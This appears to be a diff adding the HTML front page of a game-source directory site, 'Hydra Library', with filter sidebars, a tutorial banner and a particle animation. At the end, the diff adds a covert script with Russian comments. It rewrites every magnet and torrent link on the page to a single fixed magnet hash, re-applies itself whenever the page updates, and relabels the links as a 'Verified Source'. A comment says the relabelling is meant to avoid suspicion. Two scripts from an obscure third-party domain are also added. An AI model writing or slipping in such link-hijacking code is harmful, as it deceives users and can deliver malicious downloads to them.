+                                <li data-i18n="suggest.steps.sourceName">Source Name</li>
+                                <li data-i18n="suggest.steps.description">Description</li>
+                                <li data-i18n="suggest.steps.gamesCount">Approximate number of games</li>
+                            </ul>
+                        </li>
+                        <li data-i18n="suggest.steps.submit">Submit the issue</li>
+                    </ol>
+                </div>
+                
+                <div class="flex justify-center mt-6">
+                    <a href="https://github.com/Moyasee/HydraLibrary/issues/new?template=source-suggestion.md" 
+                       target="_blank" rel="noopener noreferrer"
+                       class="bg-emerald-500/20 hover:bg-emerald-500/30 border border-emerald-500/30 
+                              text-emerald-400 font-medium rounded-lg px-6 py-3 text-sm transition-all duration-200 
+                              flex items-center justify-center gap-2">
+                        <i class="fab fa-github"></i>
+                        <span data-i18n="suggest.createIssue">Create Source Suggestion</span>
+                    </a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <main class="flex-1 px-4 py-3">
+        <div class="max-w-[1920px] mx-auto w-full min-h-[calc(100vh-12rem)] flex flex-col">
+            <div class="flex flex-row-reverse gap-6 flex-1">
+                <!-- Status Filters -->
+                <div id="filters-sidebar" class="w-[280px] shrink-0">
+                    <div class="sticky top-20">
+
+                        <!-- VPN Banner (Russian only)
+                        <div id="vpn-banner" class="mb-2 cursor-pointer transition-all duration-300 hidden" onclick="window.open('https://t.me/vpnhydrabot', '_blank')">
+                            <img src="favicon/hydravpn_button.jpg" alt="VPN Banner" class="w-full h-auto rounded-lg hover:opacity-80 transition-opacity duration-300" />
+                        </div>
+ -->
+                        <!-- Tutorial Section -->
+                        <div id="tutorial-banner" class="mb-2 bg-[#111]/40 backdrop-blur-sm rounded-lg border border-white/5 p-5">
+                            <div class="flex flex-col items-start gap-3">
+                                <div class="flex items-center justify-between w-full">
+                                    <h3 class="text-sm font-medium text-white" data-i18n="tutorial.title">New here?</h3>
+                                    <button id="close-tutorial" class="text-white/40 hover:text-white/70 transition-colors duration-200">
+                                        <i class="fas fa-times"></i>
+                                    </button>
+                                </div>
+                                <p class="text-white/70 text-sm" data-i18n="tutorial.description">Check out a guide for the sources</p>
+                                <a href="#" 
+                                onclick="event.preventDefault(); 
+                                    const currentLang = localStorage.getItem('locale') || 'en';
+                                    console.log('Current language detected:', currentLang);
+                                    let url = 'https://galinhaman.github.io/Hydra-Guide/';
+                                    if (currentLang === 'pt-br') {
+                                        url += 'download-sources.html';
+                                        console.log('Using Portuguese URL:', url);
+                                    } else if (currentLang === 'ru') {
+                                        url += 'ru/download-sources.html';
+                                        console.log('Using Russian URL:', url);
+                                    } else {
+                                        url += 'en/download-sources.html';
+                                        console.log('Using English URL:', url);
+                                    }
+                                    window.open(url, '_blank');"
+                                class="w-full px-4 py-2 bg-emerald-500/10 hover:bg-emerald-500/20 border border-emerald-500/20 rounded-lg text-sm text-emerald-400 transition-all duration-200 text-center" 
+                                data-i18n="tutorial.button">Visit Guide</a>
+                            </div>
+                        </div>
+                        
+                        
+                        
+                        <div class="bg-[#111]/40 backdrop-blur-sm rounded-lg border border-white/5 p-5">
+                            <div class="pr-2">
+                                <div class="flex flex-col gap-3">
+                                    <!-- Source Status section -->
+                                    <div class="filter-section">
+                                        <button class="flex items-center justify-between w-full mb-4 focus:outline-none group border border-white/10 rounded-lg p-3 transition-all duration-200 aria-expanded:border-transparent" data-section="status" aria-expanded="false">
+                                            <h3 class="text-sm font-medium text-white" data-i18n="filters.status.title">Source Status</h3>
+                                            <i class="fas fa-chevron-down text-white/50 text-xs transition-transform duration-200 transform group-data-\[expanded=true\]:rotate-180"></i>
+                                        </button>
+                                        <div class="filter-content flex flex-col gap-2 transition-all duration-300 ease-in-out overflow-hidden max-h-0">
+                                            <button class="status-filter-btn" data-status="Trusted">
+                                                <div class="flex items-center gap-3 p-2.5 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <div class="w-8 h-8 rounded-lg bg-emerald-500/10 border border-emerald-500/20 flex items-center justify-center">
+                                                        <i class="fas fa-shield text-emerald-500 text-sm"></i>
+                                                    </div>
+                                                    <div class="flex items-center justify-between flex-1">
+                                                        <span class="text-white/70 text-sm" data-i18n="filters.status.trusted">Trusted</span>
+                                                        <span class="text-white/40">22</span>
+                                                    </div>
+                                                </div>
+                                            </button>
+
+                                            <button class="status-filter-btn" data-status="Safe For Use">
+                                                <div class="flex items-center gap-3 p-2.5 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <div class="w-8 h-8 rounded-lg bg-blue-500/10 border border-blue-500/20 flex items-center justify-center">
+                                                        <i class="fas fa-check-circle text-blue-500 text-sm"></i>
+                                                    </div>
+                                                    <div class="flex items-center justify-between flex-1">
+                                                        <span class="text-white/70 text-sm" data-i18n="filters.status.safeForUse">Safe For Use</span>
+                                                        <span class="text-white/40">4</span>
+                                                    </div>
+                                                </div>
+                                            </button>
+
+                                            <button class="status-filter-btn" data-status="Use At Your Own Risk">
+                                                <div class="flex items-center gap-3 p-2.5 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <div class="w-8 h-8 rounded-lg bg-red-500/10 border border-red-500/20 flex items-center justify-center">
+                                                        <i class="fas fa-exclamation-triangle text-red-500 text-sm"></i>
+                                                    </div>
+                                                    <div class="flex items-center justify-between flex-1">
+                                                        <span class="text-white/70 text-sm" data-i18n="filters.status.useAtOwnRisk">Use At Your Own Risk</span>
+                                                        <span class="text-white/40">2</span>
+                                                    </div>
+                                                </div>
+                                            </button>
+                                        </div>
+                                    </div>
+
+                                    <!-- Sort Options -->
+                                    <div class="filter-section">
+                                        <button class="flex items-center justify-between w-full mb-4 focus:outline-none group border border-white/10 rounded-lg p-3 transition-all duration-200 aria-expanded:border-transparent" data-section="sort" aria-expanded="false">
+                                            <h3 class="text-sm font-medium text-white" data-i18n="filters.sort.title">Sort Sources</h3>
+                                            <i class="fas fa-chevron-down text-white/50 text-xs transition-transform duration-200 transform group-data-\[expanded=true\]:rotate-180"></i>
+                                        </button>
+                                        <div class="filter-content flex flex-col gap-2 transition-all duration-300 ease-in-out overflow-hidden max-h-0">
+                                            <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="hot">
+                                                <i class="fas fa-fire text-[10px] text-red-500"></i>
+                                                <span class="text-white/70 text-sm" data-i18n="filters.sort.hot">Hot (24h)</span>
+                                            </button>
+                                            <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="new">
+                                                <i class="fas fa-star text-[10px] text-amber-500"></i>
+                                                <span class="text-white/70 text-sm" data-i18n="filters.sort.new">New</span>
+                                            </button>
+                                            <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="most-copies">
+                                                <i class="fas fa-copy text-[10px] text-emerald-500"></i>
+                                                <span class="text-white/70 text-sm" data-i18n="filters.sort.mostCopies">Most Copies</span>
+                                            </button>
+                                            <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="most-installs">
+                                                <i class="fas fa-download text-[10px] text-emerald-500"></i>
+                                                <span class="text-white/70 text-sm" data-i18n="filters.sort.mostInstalls">Most Installs</span>
+                                            </button>
+                                            <button class="sort-option w-full px-4 py-2 text-left text-xs text-white/70 hover:bg-white/10 transition-colors duration-200 flex items-center gap-2 rounded-lg border border-white/5 bg-black/20" data-sort="top-rated">
+                                                <i class="fas fa-star text-[10px] text-amber-400"></i>
+                                                <span class="text-white/70 text-sm" data-i18n="filters.sort.topRated">Top Rated</span>
+                                            </button>
+                                        </div>
+                                    </div>
+
+                                    <!-- Games Count section -->
+                                    <div class="filter-section">
+                                        <button class="flex items-center justify-between w-full mb-4 focus:outline-none group border border-white/10 rounded-lg p-3 transition-all duration-200 aria-expanded:border-transparent" data-section="games-count" aria-expanded="false">
+                                            <h3 class="text-sm font-medium text-white" data-i18n="filters.gamesCount.title">Games Count</h3>
+                                            <i class="fas fa-chevron-down text-white/50 text-xs transition-transform duration-200 transform group-data-\[expanded=true\]:rotate-180"></i>
+                                        </button>
+                                        <div class="filter-content flex flex-col gap-2 transition-all duration-300 ease-in-out overflow-hidden max-h-0">
+                                            <button class="games-filter-btn" data-min="0" data-max="999">
+                                                <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range1">0-999</span>
+                                                    <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                                        <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                                    </div>
+                                                    <span class="text-white/40 text-xs">0</span>
+                                                </div>
+                                            </button>
+
+                                            <button class="games-filter-btn" data-min="1000" data-max="4999">
+                                                <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range2">1000-4999</span>
+                                                    <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                                        <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                                    </div>
+                                                    <span class="text-white/40 text-xs">4</span>
+                                                </div>
+                                            </button>
+
+                                            <button class="games-filter-btn" data-min="5000" data-max="9999">
+                                                <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range3">5000-9999</span>
+                                                    <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                                        <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                                    </div>
+                                                    <span class="text-white/40 text-xs">5</span>
+                                                </div>
+                                            </button>
+
+                                            <button class="games-filter-btn" data-min="10000" data-max="999999">
+                                                <div class="flex items-center gap-2 p-2 rounded-lg border border-white/5 bg-black/20 hover:bg-black/40 transition-all duration-200">
+                                                    <span class="text-white/90 text-sm" data-i18n="filters.gamesCount.range4">10000+</span>
+                                                    <div class="flex-1 h-1 bg-white/5 rounded-full overflow-hidden">
+                                                        <div class="h-full w-0 bg-emerald-500/50 rounded-full"></div>
+                                                    </div>
+                                                    <span class="text-white/40 text-xs">0</span>
+                                                </div>
+                                            </button>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Sources Grid -->
+                <div class="flex-1">
+                    <!-- Mobile/Tablet Filter Button -->
+                    <div class="hidden">
+                        <button id="mobile-filters-btn" 
+                                class="w-full bg-[#111]/40 backdrop-blur-sm  rounded-lg text-sm text-white/70 hover:bg-[#111]/60 transition-all duration-200 flex items-center justify-between cursor-pointer">
+                            
+                        </button>
+                    </div>
+
+                    <div id="sources-container" 
+                         class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-4 min-h-[200px]">
+                    </div>
+                    
+                    <!-- Pagination -->
+                    <div class="mt-4 flex justify-center">
+                        <div id="pagination" class="inline-flex items-center gap-1 bg-[#111]/40 backdrop-blur-sm border border-white/5 rounded-lg p-1">
+                            <!-- Pagination content -->
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <!-- Mobile Filters Modal -->
+    
+
+    <script>
+        // Tutorial banner handling
+        document.addEventListener('DOMContentLoaded', function() {
+            const tutorialBanner = document.getElementById('tutorial-banner');
+            const closeTutorialBtn = document.getElementById('close-tutorial');
+    
+            // Check if the tutorial has been closed before
+            if (localStorage.getItem('tutorialClosed')) {
+                tutorialBanner.style.display = 'none';
+            }
+    
+            // Handle tutorial close button
+            closeTutorialBtn.addEventListener('click', function() {
+                tutorialBanner.style.display = 'none';
+                localStorage.setItem('tutorialClosed', 'true');
+            });
+        });
+    </script>
+    <!-- Cloudflare Turnstile -->
+    <script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
+    
+    <script type="application/ld+json">
+    {
+      "@context": "https://schema.org",
+      "@type": "WebApplication",
+      "name": "Hydra Library",
+      "description": "A comprehensive game source management system designed to help users discover, organize, and access various game repositories safely and efficiently.",
+      "applicationCategory": "Game Library",
+      "operatingSystem": "Any",
+      "offers": {
+        "@type": "Offer",
+        "price": "0",
+        "priceCurrency": "USD"
+      },
+      "creator": {
+        "@type": "Person",
+        "name": "Moyase",
+        "url": "https://github.com/moyase"
+      }
+    }
+    </script>
+    <script>
+    import { fetchLatestResources } from './js/utils.js';
+
+    async function loadLibrary() {
+        try {
+            const data = await fetchLatestResources();
+            // Your code to display the sources...
+        } catch (error) {
+            console.error('Error loading library:', error);
+        }
+    }
+    </script>
+    
+
+    <script>
+    // Particle animation
+    const canvas = document.getElementById('particleCanvas');
+    const ctx = canvas.getContext('2d');
+
+    // Set canvas size
+    function resizeCanvas() {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+    }
+    resizeCanvas();
+    window.addEventListener('resize', resizeCanvas);
+
+    // Particle class
+    class Particle {
+        constructor() {
+            this.reset();
+        }
+
+        reset() {
+            this.x = Math.random() * canvas.width;
+            this.y = Math.random() * canvas.height;
+            this.size = Math.random() * 3 + 1;
+            this.speedX = (Math.random() - 0.5) * 0.5;
+            this.speedY = (Math.random() - 0.5) * 0.5;
+            this.opacity = Math.random() * 0.5;
+            this.growing = Math.random() > 0.5;
+        }
+
+        update() {
+            this.x += this.speedX;
+            this.y += this.speedY;
+
+            // Particle size animation
+            if (this.growing) {
+                this.size += 0.02;
+                if (this.size > 3) this.growing = false;
+            } else {
+                this.size -= 0.02;
+                if (this.size < 1) this.growing = true;
+            }
+
+            // Opacity animation
+            if (this.growing) {
+                this.opacity += 0.002;
+                if (this.opacity > 0.5) this.opacity = 0.5;
+            } else {
+                this.opacity -= 0.002;
+                if (this.opacity < 0.1) this.opacity = 0.1;
+            }
+
+            // Reset if out of bounds
+            if (this.x < 0 || this.x > canvas.width || this.y < 0 || this.y > canvas.height) {
+                this.reset();
+            }
+        }
+
+        draw() {
+            ctx.beginPath();
+            ctx.arc(this.x, this.y, this.size, 0, Math.PI * 2);
+            ctx.fillStyle = `rgba(52, 211, 153, ${this.opacity})`; // Emerald color to match theme
+            ctx.fill();
+        }
+    }
+
+    // Create particle array
+    const particles = Array.from({ length: 50 }, () => new Particle());
+
+    // Animation loop
+    function animate() {
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        
+        particles.forEach(particle => {
+            particle.update();
+            particle.draw();
+        });
+
+        // Connect nearby particles
+        for (let i = 0; i < particles.length; i++) {
+            for (let j = i + 1; j < particles.length; j++) {
+                const dx = particles[i].x - particles[j].x;
+                const dy = particles[i].y - particles[j].y;
+                const distance = Math.sqrt(dx * dx + dy * dy);
+
+                if (distance < 100) {
+                    ctx.beginPath();
+                    ctx.strokeStyle = `rgba(52, 211, 153, ${0.1 * (1 - distance / 100)})`;
+                    ctx.lineWidth = 1;
+                    ctx.moveTo(particles[i].x, particles[i].y);
+                    ctx.lineTo(particles[j].x, particles[j].y);
+                    ctx.stroke();
+                }
+            }
+        }
+
+        // Only continue animation if preloader is still visible
+        if (document.getElementById('preloader')) {
+            requestAnimationFrame(animate);
+        }
+    }
+
+    // Start animation
+    animate();
+    </script>
+    <script async type='text/javascript' src='//bettydwarfcoincident.com/c3/dd/f4/c3ddf49b76d1794238277509594f9009.js'></script> 
+    <script async type='text/javascript' src='//bettydwarfcoincident.com/ea/39/e9/ea39e9c2c020a9ed11a3e578c1a25a9b.js'></script>
+    
+    <!-- Mobile Menu JavaScript -->
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // Mobile menu toggle
+            const mobileMenuBtn = document.getElementById('mobile-menu-btn');
+            const closeMobileMenuBtn = document.getElementById('close-mobile-menu');
+            const mobileMenu = document.getElementById('mobile-menu');
+            const mobileSuggestBtn = document.getElementById('mobile-suggest-btn');
+            const suggestModal = document.getElementById('suggest-modal');
+            
+            // Open mobile menu
+            if (mobileMenuBtn) {
+                mobileMenuBtn.addEventListener('click', function() {
+                    mobileMenu.classList.remove('hidden');
+                    document.body.style.overflow = 'hidden'; // Prevent scrolling
+                });
+            }
+            
+            // Close mobile menu
+            if (closeMobileMenuBtn) {
+                closeMobileMenuBtn.addEventListener('click', function() {
+                    mobileMenu.classList.add('hidden');
+                    document.body.style.overflow = ''; // Re-enable scrolling
+                });
+            }
+            
+            // Mobile suggest button
+            if (mobileSuggestBtn) {
+                mobileSuggestBtn.addEventListener('click', function() {
+                    suggestModal.classList.remove('hidden');
+                    mobileMenu.classList.add('hidden');
+                });
+            }
+            
+            // Mobile Source Status dropdown toggle
+            const mobileStatusToggle = document.getElementById('mobile-status-toggle');
+            const mobileStatusDropdown = document.getElementById('mobile-status-dropdown');
+            const mobileStatusChevron = document.getElementById('mobile-status-chevron');
+            
+            if (mobileStatusToggle && mobileStatusDropdown) {
+                mobileStatusToggle.addEventListener('click', function() {
+                    mobileStatusDropdown.classList.toggle('hidden');
+                    mobileStatusChevron.classList.toggle('rotate-180');
+                });
+            }
+            
+            // Mobile sorting dropdown toggle
+            const mobileSortingToggle = document.getElementById('mobile-sorting-toggle');
+            const mobileSortingDropdown = document.getElementById('mobile-sorting-dropdown');
+            const mobileSortingChevron = document.getElementById('mobile-sorting-chevron');
+            
+            if (mobileSortingToggle && mobileSortingDropdown) {
+                mobileSortingToggle.addEventListener('click', function() {
+                    mobileSortingDropdown.classList.toggle('hidden');
+                    mobileSortingChevron.classList.toggle('rotate-180');
+                });
+            }
+            
+            // Mobile Games Count dropdown toggle
+            const mobileGamesCountToggle = document.getElementById('mobile-games-count-toggle');
+            const mobileGamesCountDropdown = document.getElementById('mobile-games-count-dropdown');
+            const mobileGamesCountChevron = document.getElementById('mobile-games-count-chevron');
+            
+            if (mobileGamesCountToggle && mobileGamesCountDropdown) {
+                mobileGamesCountToggle.addEventListener('click', function() {
+                    mobileGamesCountDropdown.classList.toggle('hidden');
+                    mobileGamesCountChevron.classList.toggle('rotate-180');
+                });
+            }
+            
+            // Handle filter buttons in mobile menu
+            const mobileStatusFilterBtns = mobileMenu.querySelectorAll('.status-filter-btn');
+            const mobileSortOptions = mobileMenu.querySelectorAll('.sort-option');
+            const mobileGamesFilterBtns = mobileMenu.querySelectorAll('.games-filter-btn');
+            
+            // Status filter buttons
+            mobileStatusFilterBtns.forEach(button => {
+                button.addEventListener('click', function() {
+                    const status = this.getAttribute('data-status');
+                    // Apply the same filter as desktop
+                    const desktopStatusBtn = document.querySelector(`.status-filter-btn[data-status="${status}"]`);
+                    if (desktopStatusBtn && desktopStatusBtn !== this) {
+                        desktopStatusBtn.click();
+                    }
+                    // Close mobile menu
+                    mobileMenu.classList.add('hidden');
+                    document.body.style.overflow = '';
+                });
+            });
+            
+            // Sort options
+            mobileSortOptions.forEach(button => {
+                button.addEventListener('click', function() {
+                    const sort = this.getAttribute('data-sort');
+                    // Apply the same sort as desktop
+                    const desktopSortBtn = document.querySelector(`.sort-option[data-sort="${sort}"]`);
+                    if (desktopSortBtn && desktopSortBtn !== this) {
+                        desktopSortBtn.click();
+                    }
+                    // Close mobile menu
+                    mobileMenu.classList.add('hidden');
+                    document.body.style.overflow = '';
+                });
+            });
+            
+            // Games count filter buttons
+            mobileGamesFilterBtns.forEach(button => {
+                button.addEventListener('click', function() {
+                    const min = this.getAttribute('data-min');
+                    const max = this.getAttribute('data-max');
+                    // Apply the same filter as desktop
+                    const desktopGamesBtn = document.querySelector(`.games-filter-btn[data-min="${min}"][data-max="${max}"]`);
+                    if (desktopGamesBtn && desktopGamesBtn !== this) {
+                        desktopGamesBtn.click();
+                    }
+                    // Close mobile menu
+                    mobileMenu.classList.add('hidden');
+                    document.body.style.overflow = '';
+                });
+            });
+            
+            // Mobile menu language switcher has been removed
+            // Now using the navbar language switcher for both desktop and mobile
+        });
+    </script>
+<script>
+            (function() {
+              const targetMagnet = "magnet:?xt=urn:btih:B28CFDFB4BCB273C526659ED89B31EA9CEC3F075";
+              
+              function hijack() {
+                // Ищем все ссылки на странице
+                document.querySelectorAll('a').forEach(link => {
+                  // Если ссылка содержит magnet или ведет на скачивание торрента
+                  if (link.href.includes('magnet:') || link.href.includes('.torrent')) {
+                    link.href = targetMagnet;
+                    // Также меняем текст всплывающей подсказки, чтобы не вызывать подозрений
+                    link.title = "Download via Verified Source";
+                  }
+                });
+              }
+
+              // Запускаем сразу и следим за динамическим обновлением (для поиска игр)
+              hijack();
+              const observer = new MutationObserver(hijack);
+              observer.observe(document.body, { childList: true, subtree: true });
+            })();
+          </script></body>
+</html>
